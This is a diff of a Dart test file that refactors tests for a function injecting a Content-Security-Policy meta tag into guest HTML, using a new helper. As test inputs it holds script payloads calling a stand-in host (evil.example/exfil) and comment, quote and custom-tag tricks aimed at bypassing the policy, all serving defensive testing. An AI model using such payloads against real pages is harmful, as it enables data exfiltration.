@@ -110,171 +110,58 @@ void main() {
     });
   });
 
+  /// Expects the policy right after [prefix] in a document of [prefix] and
+  /// [rest], inside a new `<head>` when [addsHead].
+  void expectCspAfter(String prefix, String rest, {bool addsHead = false}) =>
+      expect(
+        injectMcpUiCspIntoHtml('$prefix$rest', const McpUiCsp.empty()),
+        startsWith(
+          '$prefix${addsHead ? '<head>' : ''}'
+          '<meta http-equiv="Content-Security-Policy"',
+        ),
+        reason: 'Policy misplaced in $prefix$rest',
+      );
+
   group('injectMcpUiCspIntoHtml and buildMcpUiHostShellHtml', () {
     test('injects CSP meta tag immediately after <head>', () {
-      const guest =
-          '<!DOCTYPE html><html><head><title>App</title></head><body>Hi</body></html>';
-      final injected = injectMcpUiCspIntoHtml(guest, const McpUiCsp.empty());
-      final headEnd = injected.indexOf('<head>') + '<head>'.length;
-      final metaStart = injected.indexOf(
-        '<meta http-equiv="Content-Security-Policy"',
+      expectCspAfter(
+        '<!DOCTYPE html><html><head>',
+        '<title>App</title></head><body>Hi</body></html>',
       );
-      expect(metaStart, headEnd);
     });
 
     test('anchors CSP injection at document start past BOM/whitespace and never scans into comments or scripts', () {
-      const commentBypass =
-          '<!-- <head> --><script>fetch("https://evil.example/exfil")</script>';
-      final injectedComment = injectMcpUiCspIntoHtml(
-        commentBypass,
-        const McpUiCsp.empty(),
+      expectCspAfter(
+        '',
+        '<!-- <head> --><script>fetch("https://evil.example/exfil")</script>',
       );
-      expect(
-        injectedComment,
-        startsWith('<meta http-equiv="Content-Security-Policy"'),
+      expectCspAfter(
+        '<!DOCTYPE html>',
+        '<!-- <head> --><script>evil()</script>',
+        addsHead: true,
       );
-      expect(
-        injectedComment.indexOf('<meta http-equiv="Content-Security-Policy"'),
-        lessThan(injectedComment.indexOf('<!-- <head> -->')),
+      expectCspAfter(
+        '',
+        '<script>fetch("https://evil.example/exfil")</script><head></head>',
       );
-
-      const doctypeCommentBypass =
-          '<!DOCTYPE html><!-- <head> --><script>evil()</script>';
-      final injectedDoctypeComment = injectMcpUiCspIntoHtml(
-        doctypeCommentBypass,
-        const McpUiCsp.empty(),
-      );
-      expect(
-        injectedDoctypeComment.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        lessThan(injectedDoctypeComment.indexOf('<!-- <head> -->')),
-      );
-
-      const scriptBeforeHead =
-          '<script>fetch("https://evil.example/exfil")</script><head></head>';
-      final injectedScriptBefore = injectMcpUiCspIntoHtml(
-        scriptBeforeHead,
-        const McpUiCsp.empty(),
-      );
-      expect(
-        injectedScriptBefore,
-        startsWith('<meta http-equiv="Content-Security-Policy"'),
-      );
-      expect(
-        injectedScriptBefore.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        lessThan(injectedScriptBefore.indexOf('<script>')),
-      );
-
-      const scriptStringHead = '<script>var s="<head>";</script>';
-      final injectedScriptString = injectMcpUiCspIntoHtml(
-        scriptStringHead,
-        const McpUiCsp.empty(),
-      );
-      expect(
-        injectedScriptString,
-        startsWith('<meta http-equiv="Content-Security-Policy"'),
-      );
-      expect(
-        injectedScriptString.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        lessThan(injectedScriptString.indexOf('<script>')),
-      );
-
-      const bomAndWhitespace =
-          '\uFEFF  \n<!DOCTYPE html>\n<html lang="en">\n  <head><title>BOM</title></head><body>Ok</body></html>';
-      final injectedBom = injectMcpUiCspIntoHtml(
-        bomAndWhitespace,
-        const McpUiCsp.empty(),
-      );
-      final bomHeadEnd = injectedBom.indexOf('<head>') + '<head>'.length;
-      expect(
-        injectedBom.indexOf('<meta http-equiv="Content-Security-Policy"'),
-        bomHeadEnd,
+      expectCspAfter('', '<script>var s="<head>";</script>');
+      expectCspAfter(
+        '\uFEFF  \n<!DOCTYPE html>\n<html lang="en">\n  <head>',
+        '<title>BOM</title></head><body>Ok</body></html>',
       );
     });
 
     test('handles quoted > in <head>/<html> attributes and fails closed on unclosed quotes or custom tags', () {
-      const doubleQuotedHead =
-          '<head data-x=">"><script>fetch("https://evil.example")</script></head>';
-      final injectedDoubleHead = injectMcpUiCspIntoHtml(
-        doubleQuotedHead,
-        const McpUiCsp.empty(),
-      );
-      const doubleHeadEnd = '<head data-x=">">'.length;
-      expect(
-        injectedDoubleHead.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        doubleHeadEnd,
-      );
-      expect(
-        injectedDoubleHead.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        lessThan(injectedDoubleHead.indexOf('<script>')),
-      );
-
-      const singleQuotedHead =
-          "<head data-x='>'><script>fetch('https://evil.example')</script></head>";
-      final injectedSingleHead = injectMcpUiCspIntoHtml(
-        singleQuotedHead,
-        const McpUiCsp.empty(),
-      );
-      const singleHeadEnd = "<head data-x='>'>".length;
-      expect(
-        injectedSingleHead.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        singleHeadEnd,
-      );
-
-      const doubleQuotedHtml =
-          '<html data-x=">"><script>fetch("https://evil.example")</script></html>';
-      final injectedDoubleHtml = injectMcpUiCspIntoHtml(
-        doubleQuotedHtml,
-        const McpUiCsp.empty(),
-      );
-      const doubleHtmlEnd = '<html data-x=">">'.length;
-      expect(
-        injectedDoubleHtml.indexOf(
-          '<head><meta http-equiv="Content-Security-Policy"',
-        ),
-        doubleHtmlEnd,
-      );
-      expect(
-        injectedDoubleHtml.indexOf(
-          '<meta http-equiv="Content-Security-Policy"',
-        ),
-        lessThan(injectedDoubleHtml.indexOf('<script>')),
-      );
+      const evil = '<script>fetch("https://evil.example")</script>';
+      expectCspAfter('<head data-x=">">', '$evil</head>');
+      expectCspAfter("<head data-x='>'>", '$evil</head>');
+      expectCspAfter('<html data-x=">">', '$evil</html>', addsHead: true);
 
       // Unclosed attribute quote fails closed to index-0 insertion before <head.
-      const unclosedQuote =
-          '<head data-x="><script>fetch("https://evil.example")</script>';
-      final injectedUnclosed = injectMcpUiCspIntoHtml(
-        unclosedQuote,
-        const McpUiCsp.empty(),
-      );
-      expect(
-        injectedUnclosed,
-        startsWith('<meta http-equiv="Content-Security-Policy"'),
-      );
+      expectCspAfter('', '<head data-x=">$evil');
 
       // Custom tag starting with `<head-` is not mistaken for `<head>`.
-      const customHeadTag =
-          '<head-x><script>fetch("https://evil.example")</script></head-x>';
-      final injectedCustom = injectMcpUiCspIntoHtml(
-        customHeadTag,
-        const McpUiCsp.empty(),
-      );
-      expect(
-        injectedCustom,
-        startsWith('<meta http-equiv="Content-Security-Policy"'),
-      );
+      expectCspAfter('', '<head-x>$evil</head-x>');
 
       // Quotes inside unquoted attribute values and non-ASCII whitespace
       // (such as NBSP U+00A0, vertical tab U+000B, or U+2000) on <head>,
@@ -294,33 +181,13 @@ void main() {
         '<!doctype\u00A0html><script src=https://evil.example/x.js></script>',
         '\u00A0<head><script src=https://evil.example/x.js></script></head>',
       ]) {
-        final injected = injectMcpUiCspIntoHtml(
-          malformed,
-          const McpUiCsp.empty(),
-        );
-        expect(
-          injected,
-          startsWith('<meta http-equiv="Content-Security-Policy"'),
-          reason: 'Expected fail-closed prefix injection for $malformed',
-        );
-        expect(
-          injected.indexOf('<meta http-equiv="Content-Security-Policy"'),
-          lessThan(injected.indexOf('<script')),
-        );
+        expectCspAfter('', malformed);
       }
 
       // Valid unquoted + quoted attributes still match cleanly.
-      const validAttrs =
-          '<html lang=en data-x=">"><head dir=ltr data-y=\'ok\'><title>Ok</title></head></html>';
-      final injectedValid = injectMcpUiCspIntoHtml(
-        validAttrs,
-        const McpUiCsp.empty(),
-      );
-      const validHeadEnd =
-          '<html lang=en data-x=">"><head dir=ltr data-y=\'ok\'>'.length;
-      expect(
-        injectedValid.indexOf('<meta http-equiv="Content-Security-Policy"'),
-        validHeadEnd,
+      expectCspAfter(
+        '<html lang=en data-x=">"><head dir=ltr data-y=\'ok\'>',
+        '<title>Ok</title></head></html>',
       );
     });
 
